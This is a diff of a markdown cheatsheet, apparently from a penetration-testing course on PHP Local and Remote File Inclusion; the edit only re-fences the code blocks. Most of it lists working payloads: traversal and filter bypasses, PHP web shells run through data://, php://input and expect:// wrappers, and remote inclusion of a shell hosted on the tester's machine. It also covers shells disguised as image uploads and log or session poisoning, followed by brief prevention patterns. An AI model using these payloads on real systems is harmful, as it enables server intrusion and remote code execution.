@@ -38,37 +38,53 @@ Covers Local File Inclusion (LFI) and Remote File Inclusion (RFI) end-to-end: ho
 ## Tools & Commands
 Official module cheatsheet, extended with commands demonstrated across all 11 sections:
 
-```
 ### Local File Inclusion - basics
+
+```
 /index.php?language=/etc/passwd                                                                    # basic LFI
 /index.php?language=../../../../etc/passwd                                                          # LFI with path traversal
 /index.php?language=/../../../etc/passwd                                                            # LFI with name prefix trick
 /index.php?language=./languages/../../../../etc/passwd                                              # LFI staying within an "approved" path prefix
+```
 
 ### LFI Bypasses
+
+```
 /index.php?language=....//....//....//....//etc/passwd                                              # bypass naive single-pass ../ stripping
 /index.php?language=%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%65%74%63%2f%70%61%73%73%77%64                # bypass filters via URL encoding (encodes ../../../../etc/passwd)
 /index.php?language=non_existing_directory/../../../etc/passwd/./././. [repeat ~2048 times]           # bypass appended extension via path truncation (obsolete on modern PHP)
 echo -n "non_existing_directory/../../../etc/passwd/" && for i in {1..2048}; do echo -n "./"; done     # generate the above truncation payload
 /index.php?language=../../../../etc/passwd%00                                                        # bypass appended extension via null byte (obsolete on modern PHP >= 5.3.4)
+```
 
 ### PHP Filters - source code disclosure
+
+```
 ffuf -w /opt/useful/seclists/Discovery/Web-Content/directory-list-2.3-small.txt:FUZZ -u http://SERVER_IP:PORT/FUZZ.php   # fuzz for available PHP pages
 /index.php?language=php://filter/read=convert.base64-encode/resource=config                          # read PHP source (not execute) via base64 filter wrapper
 echo 'PD9waHAK...SNIP...' | base64 -d                                                                  # decode captured source code
+```
 
 ### Checking allow_url_include / expect
+
+```
 curl "http://SERVER_IP:PORT/index.php?language=php://filter/read=convert.base64-encode/resource=../../../../etc/php/7.4/apache2/php.ini"   # read PHP config via LFI (apache) -- or fpm/php.ini for Nginx
 echo 'W1BIUF0K...SNIP...' | base64 -d | grep allow_url_include                                         # check allow_url_include = On/Off
 echo 'W1BIUF0K...SNIP...' | base64 -d | grep expect                                                    # check for extension=expect
+```
 
 ### Remote Code Execution - PHP Wrappers
+
+```
 echo '<?php system($_GET["cmd"]); ?>' | base64                                                          # base64-encode a basic PHP web shell
 /index.php?language=data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWyJjbWQiXSk7ID8%2BCg%3D%3D&cmd=id   # RCE via data:// wrapper
 curl -s -X POST --data '<?php system($_GET["cmd"]); ?>' "http://SERVER_IP:PORT/index.php?language=php://input&cmd=id"   # RCE via php://input wrapper (payload in POST body)
 curl -s "http://SERVER_IP:PORT/index.php?language=expect://id"                                        # RCE via expect:// wrapper (if the expect extension is loaded)
+```
 
 ### Remote File Inclusion (RFI)
+
+```
 /index.php?language=http://127.0.0.1:80/index.php                                                      # verify RFI safely via local loopback first
 echo '<?php system($_GET["cmd"]); ?>' > shell.php && sudo python3 -m http.server LISTENING_PORT         # host a web shell via HTTP (preferred, common ports less likely firewalled)
 /index.php?language=http://OUR_IP:LISTENING_PORT/shell.php&cmd=id                                       # include the remote PHP shell (needs allow_url_include on)
@@ -77,16 +93,22 @@ sudo python -m pyftpdlib -p 21                                                  
 curl 'http://SERVER_IP:PORT/index.php?language=ftp://user:pass@OUR_IP/shell.php&cmd=id'                 # with FTP auth if anonymous is disabled
 impacket-smbserver -smb2support share $(pwd)                                                             # host a web shell via SMB (Windows targets -- bypasses allow_url_include)
 /index.php?language=\\OUR_IP\share\shell.php&cmd=whoami                                                 # include via UNC path
+```
 
 ### LFI + Upload
+
+```
 echo 'GIF8<?php system($_GET["cmd"]); ?>' > shell.gif                                                   # malicious "image" with valid GIF8 magic bytes + embedded PHP
 /index.php?language=./profile_images/shell.gif&cmd=id                                                   # RCE via LFI-including the uploaded "image"
 echo '<?php system($_GET["cmd"]); ?>' > shell.php && zip shell.jpg shell.php                            # malicious ZIP archive disguised as a .jpg
 /index.php?language=zip://./profile_images/shell.jpg%23shell.php&cmd=id                                 # RCE via zip:// wrapper (note: %23 = # separator)
 php --define phar.readonly=0 shell.php && mv shell.phar shell.jpg                                       # malicious PHAR archive disguised as a .jpg (shell.php builds it via the Phar class)
 /index.php?language=phar://./profile_images/shell.jpg%2Fshell.txt&cmd=id                                # RCE via phar:// wrapper
+```
 
 ### Log / Session Poisoning
+
+```
 /index.php?language=/var/lib/php/sessions/sess_nhhv8i0o6ua4g88bkdl9u1fdsd                               # read PHP session file contents
 /index.php?language=%3C%3Fphp%20system%28%24_GET%5B%22cmd%22%5D%29%3B%3F%3E                             # poison the session (URL-encoded PHP payload, e.g. as a tracked value)
 /index.php?language=/var/lib/php/sessions/sess_nhhv8i0o6ua4g88bkdl9u1fdsd&cmd=id                        # RCE via the now-poisoned session file
@@ -94,14 +116,20 @@ echo -n "User-Agent: <?php system(\$_GET['cmd']); ?>" > Poison && curl -s "http:
 curl -s "http://SERVER_IP:PORT/index.php" -A '<?php system($_GET["cmd"]); ?>'                           # equivalent, simpler poisoning via curl -A
 /index.php?language=/var/log/apache2/access.log&cmd=id                                                  # RCE via the now-poisoned access log
 /index.php?language=/proc/self/environ                                                                  # fallback User-Agent reflection point if logs aren't readable
+```
 
 ### Fuzzing
+
+```
 ffuf -w /opt/useful/SecLists/Discovery/Web-Content/burp-parameter-names.txt:FUZZ -u 'http://SERVER_IP:PORT/index.php?FUZZ=value'   # fuzz for the vulnerable parameter name
 ffuf -w /opt/useful/SecLists/Fuzzing/LFI/LFI-Jhaddix.txt:FUZZ -u 'http://SERVER_IP:PORT/index.php?language=FUZZ'                   # fuzz known LFI payloads/paths
 ffuf -w /opt/useful/SecLists/Discovery/Web-Content/default-web-root-directory-linux.txt:FUZZ -u 'http://SERVER_IP:PORT/index.php?language=../../../../FUZZ/index.php'   # fuzz for the webroot path
 ffuf -w ./LFI-WordList-Linux:FUZZ -u 'http://SERVER_IP:PORT/index.php?language=../../../../FUZZ'                                    # fuzz server configuration/log file paths
+```
 
 ### Prevention (defender-side code patterns)
+
+```
 basename($input)                                                                                        # PHP: strip to filename-only, defeats traversal (but can't enter subdirs)
 while(substr_count($input, '../', 0)) { $input = str_replace('../', '', $input); };                     # PHP: recursive ../ stripping (handles nested bypass attempts)
 allow_url_fopen = Off / allow_url_include = Off                                                          # php.ini: globally disable remote file inclusion
